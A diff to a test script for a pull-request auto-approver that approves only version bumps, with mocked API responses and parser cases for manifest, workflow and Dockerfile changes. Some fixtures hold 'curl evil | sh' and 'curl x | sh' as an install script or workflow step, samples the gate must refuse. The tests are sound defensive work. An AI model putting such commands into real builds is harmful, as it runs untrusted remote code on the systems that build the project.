@@ -28,7 +28,7 @@ readonly head_sha
 # harness <scenario> -> prints the helper's stdout, then "rc=<n>" and "posts=<n>".
 harness() {
   python3 -B -I - "${HELPER_OVERRIDE:-$helper}" "$work_dir/token" "$head_sha" "$1" "${2:-}" <<'PY'
-import importlib.machinery, importlib.util, sys, io, contextlib
+import importlib.machinery, importlib.util, sys, io, contextlib, base64
 helper, token_file, head, scenario, extra = sys.argv[1:6]
 loader = importlib.machinery.SourceFileLoader("pr_approve", helper)
 spec = importlib.util.spec_from_loader("pr_approve", loader)
@@ -69,14 +69,34 @@ def fake(token, method, path, body, retry):
         if scenario == "lint-pending": runs[-1] = {"name": "lint", "status": "in_progress", "conclusion": None, "app": {"id": 15368}}
         return {"check_runs": runs}, H()
     if path.endswith("/status") or "/status?" in path: return {"statuses": ([{"context": "lint", "state": "pending"}] if scenario == "status-pending" else [{"context": "tests", "state": "failure"}] if scenario == "status-red-bound" else [])}, H()
+    if "/compare/" in path:
+        return {"merge_base_commit": {"sha": "f" * 40}}, H()
+    if "/contents/" in path:
+        if scenario == "content-404": raise mod.Failure("APPROVER_REQUEST_FAILED http=404 path=contents")
+        name = path.split("/contents/")[1].split("?")[0]
+        is_head = path.endswith(head)
+        workflow = "jobs:\n  t:\n    steps:\n      - uses: actions/checkout@v7.0.%d\n      - run: echo hi\n"
+        cargo = '[package]\nname = "w"\nversion = "0.1.0"\n\n[dependencies]\nserde = "1.0.%d"\n'
+        package = '{\n  "name": "x",\n  "devDependencies": {\n    "vitest": "^4.1.%d"\n  }\n}\n'
+        docker = "FROM alpine:3.%s\nRUN echo hi\n"
+        if scenario == "run-block-uses": workflow = "jobs:\n  t:\n    steps:\n      - run: |\n          uses: actions/checkout@v7.0.%d\n"
+        if scenario == "cargo-git-table": cargo = '[dependencies.serde]\nversion = "1.0.%d"\ngit = "https://example.invalid/serde"\n'
+        if scenario == "npm-non-dep": package = '{\n  "scripts": {\n    "vitest": "^4.1.%d"\n  }\n}\n'
+        if scenario == "docker-heredoc": docker = "FROM alpine:3.19\nRUN <<EOF\nFROM alpine:3.%s\nEOF\n"
+        texts = {"package.json": package % (5 if is_head else 4), ".github/workflows/ci.yml": workflow % (1 if is_head else 0),
+                 "web/Cargo.toml": cargo % (2 if is_head else 1), "Dockerfile": docker % ("20" if is_head else "19")}
+        text = texts[name]
+        return {"type": "file", "encoding": "base64", "size": len(text), "content": base64.b64encode(text.encode()).decode()}, H()
     if "/pulls/7/files" in path:
         names = ["package.json", "pnpm-lock.yaml", ".github/workflows/ci.yml", "web/Cargo.toml"]
         if scenario == "source-edit": names.append("src/main.rs")
+        if scenario in ("docker-ok", "docker-heredoc"): names.append("Dockerfile")
         patches = {
             "package.json": '@@ -1,3 +1,3 @@\n {\n-  "vitest": "^4.1.4",\n+  "vitest": "^4.1.5",\n }',
             ".github/workflows/ci.yml": "@@ -1 +1 @@\n-      - uses: actions/checkout@v7.0.0\n+      - uses: actions/checkout@v7.0.1",
             "web/Cargo.toml": '@@ -1 +1 @@\n-serde = "1.0.1"\n+serde = "1.0.2"',
             "src/main.rs": "@@ -1 +1 @@\n-fn a() {}\n+fn b() {}",
+            "Dockerfile": "@@ -1 +1 @@\n-FROM alpine:3.19\n+FROM alpine:3.20",
         }
         if scenario == "script-added": patches["package.json"] = '@@ -1 +1,2 @@\n+  "postinstall": "curl evil | sh",\n   "a": "1"'
         if scenario == "run-added": patches[".github/workflows/ci.yml"] = "@@ -1 +1,2 @@\n+      - run: curl evil | sh\n       x"
@@ -168,6 +188,72 @@ for kind in script-added run-added git-dep no-patch; do
 done
 out="$(harness script-added)"
 assert_contains "the changed file is named" "$out" "files=package.json"
+echo "=== approve: whole files, parsed (#1198) ==="
+out="$(harness ok)"
+assert_contains "a version-only change in a manifest, a workflow and a Cargo file is approved on the parsed read" "$out" "NOTE: APPROVER_APPROVED"
+out="$(harness docker-ok)"
+assert_contains "a FROM tag change in a Dockerfile is approved" "$out" "NOTE: APPROVER_APPROVED"
+for kind in run-block-uses cargo-git-table npm-non-dep docker-heredoc; do
+  out="$(harness "$kind")"
+  assert_contains "a ${kind} change that its patch lines pass is refused on the parsed read" "$out" "reason=parsed"
+  assert_contains "a ${kind} change approves nothing" "$out" "posts=0"
+done
+out="$(harness content-404)"
+assert_contains "a file that cannot be read fails closed" "$out" "APPROVER_REQUEST_FAILED"
+assert_contains "an unreadable file approves nothing" "$out" "posts=0"
+rules_cases="$(python3 -B -I - "${work_dir}/lib/pr-approve-patch" <<'PY'
+import importlib.machinery, importlib.util, sys
+loader = importlib.machinery.SourceFileLoader("rules", sys.argv[1])
+spec = importlib.util.spec_from_loader("rules", loader)
+mod = importlib.util.module_from_spec(spec); sys.dont_write_bytecode = True; loader.exec_module(mod)
+WF = ".github/workflows/ci.yml"
+def wf(*body): return "jobs:\n  t:\n    steps:\n" + "".join("      " + line + "\n" for line in body)
+cases = [
+  ("a version change under a dependency table with no source is accepted", "Cargo.toml", '[dependencies.a]\nversion = "1.0.1"\n', '[dependencies.a]\nversion = "1.0.2"\n', True),
+  ("a version change beside an unchanged git source is left for the owner", "Cargo.toml", '[dependencies.a]\nversion = "1.0.1"\ngit = "https://x.invalid/a"\n', '[dependencies.a]\nversion = "1.0.2"\ngit = "https://x.invalid/a"\n', False),
+  ("a version change beside an unchanged path source is left for the owner", "Cargo.toml", '[dependencies]\na = { version = "1.0.1", path = "../a" }\n', '[dependencies]\na = { version = "1.0.2", path = "../a" }\n', False),
+  ("a quoted source key is a source key too", "Cargo.toml", '[dependencies]\na = { version = "1.0.1", "git" = "https://x.invalid/a" }\n', '[dependencies]\na = { version = "1.0.2", "git" = "https://x.invalid/a" }\n', False),
+  ("a new source key on a bumped dependency is refused", "Cargo.toml", '[dependencies]\na = { version = "1.0.1" }\n', '[dependencies]\na = { version = "1.0.2", git = "https://x.invalid/a" }\n', False),
+  ("the package version is not a dependency version", "Cargo.toml", '[package]\nname = "w"\nversion = "0.1.0"\n', '[package]\nname = "w"\nversion = "0.1.1"\n', False),
+  ("a build setting that holds a version-like string is not a dependency", "Cargo.toml", '[package]\nname = "w"\nrust-version = "1.80"\n', '[package]\nname = "w"\nrust-version = "1.81"\n', False),
+  ("a python requirement bump with the same marker is accepted", "pyproject.toml", '[project]\ndependencies = ["a>=1.0; python_version >= \'3.9\'"]\n', '[project]\ndependencies = ["a>=1.1; python_version >= \'3.9\'"]\n', True),
+  ("a python requirement whose marker changed is refused", "pyproject.toml", '[project]\ndependencies = ["a>=1.0; python_version >= \'3.9\'"]\n', '[project]\ndependencies = ["a>=1.1; python_version >= \'3.8\'"]\n', False),
+  ("a python requirement that swaps the package is refused", "pyproject.toml", '[project]\ndependencies = ["a>=1.0"]\n', '[project]\ndependencies = ["b>=1.0"]\n', False),
+  ("a python requirement that becomes a url is refused", "pyproject.toml", '[project]\ndependencies = ["a>=1.0"]\n', '[project]\ndependencies = ["a @ https://x.invalid/a.whl"]\n', False),
+  ("a dependency group bump is accepted", "pyproject.toml", '[dependency-groups]\ndev = ["pytest>=8.0"]\n', '[dependency-groups]\ndev = ["pytest>=8.1"]\n', True),
+  ("a requires-python change is not a dependency bump", "pyproject.toml", '[project]\nrequires-python = ">=3.10"\n', '[project]\nrequires-python = ">=3.11"\n', False),
+  ("a poetry python constraint is not a dependency bump", "pyproject.toml", '[tool.poetry.dependencies]\npython = "^3.10"\n', '[tool.poetry.dependencies]\npython = "^3.11"\n', False),
+  ("a poetry dependency bump is accepted", "pyproject.toml", '[tool.poetry.dependencies]\nrequests = "^2.30"\n', '[tool.poetry.dependencies]\nrequests = "^2.31"\n', True),
+  ("a broken toml head is refused", "Cargo.toml", '[dependencies]\na = "1.0.1"\n', '[dependencies\na = "1.0.2"\n', False),
+  ("a dependency added beside a bump is refused", "package.json", '{"dependencies":{"a":"^1.0.0"}}', '{"dependencies":{"a":"^1.0.1","b":"^1.0.0"}}', False),
+  ("an npm alias bump keeps its alias", "package.json", '{"dependencies":{"a":"npm:b@^1.0.0"}}', '{"dependencies":{"a":"npm:b@^1.0.1"}}', True),
+  ("an npm alias that points at another package is refused", "package.json", '{"dependencies":{"a":"npm:b@^1.0.0"}}', '{"dependencies":{"a":"npm:c@^1.0.0"}}', False),
+  ("a dependency moved to a git url is refused", "package.json", '{"dependencies":{"a":"^1.0.0"}}', '{"dependencies":{"a":"github:x/a#v1"}}', False),
+  ("a key that is also a version-like string outside the dependency sections is refused", "package.json", '{"engines":{"node":">=20"}}', '{"engines":{"node":">=22"}}', False),
+  ("a uses pin change outside a script block is accepted", WF, wf("- uses: a/b@v1", "- run: echo"), wf("- uses: a/b@v2", "- run: echo"), True),
+  ("a uses-looking line in a run block is script text", WF, wf("- run: |", "    uses: a/b@v1"), wf("- run: |", "    uses: a/b@v2"), False),
+  ("a uses-looking line in a folded block is script text", WF, wf("- run: >", "    uses: a/b@v1"), wf("- run: >", "    uses: a/b@v2"), False),
+  ("a uses-looking line continuing a plain scalar is script text", WF, wf("- run: echo one", "    uses: a/b@v1"), wf("- run: echo one", "    uses: a/b@v2"), False),
+  ("a uses-looking line in a multi-line quoted scalar is script text", WF, wf('- run: "one', '    uses: a/b@v1"'), wf('- run: "one', '    uses: a/b@v2"'), False),
+  ("a uses pin that swaps the action is refused", WF, wf("- uses: a/b@v1"), wf("- uses: c/d@v1"), False),
+  ("a workflow that gains a line is refused", WF, wf("- uses: a/b@v1"), wf("- uses: a/b@v1", "- run: curl x | sh"), False),
+  ("a sha pin bump with a changed comment is accepted", WF, wf("- uses: a/b@" + "1" * 40 + " # v1.0.0"), wf("- uses: a/b@" + "2" * 40 + " # v1.0.1"), True),
+  ("a pre-commit rev bump is accepted", ".pre-commit-config.yaml", "repos:\n  - repo: https://x.invalid/r\n    rev: v1.0.0\n", "repos:\n  - repo: https://x.invalid/r\n    rev: v1.0.1\n", True),
+  ("a pre-commit repo swap is refused", ".pre-commit-config.yaml", "repos:\n  - repo: https://x.invalid/r\n    rev: v1.0.0\n", "repos:\n  - repo: https://y.invalid/r\n    rev: v1.0.0\n", False),
+  ("a base image tag change is accepted", "Dockerfile", "FROM alpine:3.19\nRUN echo hi\n", "FROM alpine:3.20\nRUN echo hi\n", True),
+  ("a FROM line inside a heredoc body is script text", "Dockerfile", "FROM alpine:3.19\nRUN <<EOF\nFROM alpine:3.19\nEOF\n", "FROM alpine:3.19\nRUN <<EOF\nFROM alpine:3.20\nEOF\n", False),
+  ("a FROM-looking line on a continuation is script text", "Dockerfile", "FROM alpine:3.19\nRUN echo \\\nFROM alpine:3.19\n", "FROM alpine:3.19\nRUN echo \\\nFROM alpine:3.20\n", False),
+  ("a heredoc closed by a tab-indented marker ends at it", "Dockerfile", "RUN <<-EOF\n\tx\n\tEOF\nFROM alpine:3.19\n", "RUN <<-EOF\n\tx\n\tEOF\nFROM alpine:3.20\n", True),
+  ("a dockerfile with an escape directive is not read", "Dockerfile", "# escape=`\nFROM alpine:3.19\n", "# escape=`\nFROM alpine:3.20\n", False),
+  ("a file of a kind the gate does not know is refused", "src/main.rs", "a", "b", False),
+]
+for label, name, base, head, want in cases:
+    print(f"{label}|{'ok' if mod.parsed_change_ok(name, base, head) is want else 'WRONG'}")
+PY
+)"
+while IFS='|' read -r label verdict; do
+  assert_contains "$label" "$verdict" "ok"
+done <<<"$rules_cases"
 out="$(harness classic-app-wrong)"
 assert_contains "a classic check tied to another app is not satisfied by this app's run" "$out" "checks=lint@app777"
 out="$(harness classic-app-any)"
